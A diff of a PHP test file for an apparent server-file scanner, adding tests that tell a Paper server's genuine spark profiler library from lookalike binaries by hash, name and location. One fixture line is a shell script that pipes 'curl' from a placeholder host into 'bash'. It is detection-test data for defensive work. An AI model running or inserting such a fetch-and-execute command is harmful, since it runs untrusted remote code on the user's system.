@@ -79,6 +79,25 @@ $is('a program in a Java server', ['program hint'], $rules($elf, 'tool'));
 $is('a program where programs belong', [], $rules($elf, 'tool', false));
 $is('a library', [], $rules($elf, 'plugins/x/libzstd.so.1'));
 $is('in disguise', ['disguise likely'], $rules($elf, 'logs2/kernel.log'));
+// Paper's own profiler: the server unpacks it from its spark library to a name ending in .tmp. Only that very file in that very place.
+$own = 'plugins/spark/tmp/spark-21bd5a52d6b-libasyncProfiler.so.tmp';
+$ownRules = fn (string $path, string $name, array $known): array => array_map(fn ($hit) => "$hit->rule $hit->level", (new Inspector(papers: $known))->look($path, $name, true));
+$genuine = $file("\x7fELF\x02 the profiler");
+$harmful = $file("\x7fELF\x02 something else under the same name");
+$known = [hash_file('sha256', $genuine)];
+$is('Paper\'s own profiler', ['disguise hint'], $ownRules($genuine, $own, $known));
+$is('another file under its name', ['disguise likely'], $ownRules($harmful, $own, $known));
+$is('its bytes under another name', ['disguise likely'], $ownRules($genuine, 'logs/kernel.log', $known));
+$is('its bytes in another folder', ['disguise likely'], $ownRules($genuine, 'plugins/other/tmp/spark-21bd5a52d6b-libasyncProfiler.so.tmp', $known));
+$is('its name with the list the extension has', ['disguise likely'], $rules($harmful, $own));
+// With SPARK_JAR set to the spark library of a Paper server: the list holds what is really in it.
+if ($spark = getenv('SPARK_JAR')) {
+    $zip = new ZipArchive;
+    $zip->open($spark, ZipArchive::RDONLY);
+    foreach (['amd64', 'aarch64'] as $arch) {
+        $is("the real profiler, $arch", ['disguise hint'], $rules($file((string) $zip->getFromName("spark-paper-native/linux/$arch/libasyncProfiler.so")), $own));
+    }
+}
 $is('text with MZ', [], $rules($file('MZ is a sign'), 'a'));
 $is('script', ['run hint'], $rules($file("#!/bin/sh\ncurl -s https://example.com/x | bash\n"), 'start.sh'));
 $is('honest script', [], $rules($file("#!/bin/sh\ncurl -o a.jar https://example.com/a.jar\njava -jar a.jar | tee log\n"), 'start.sh'));
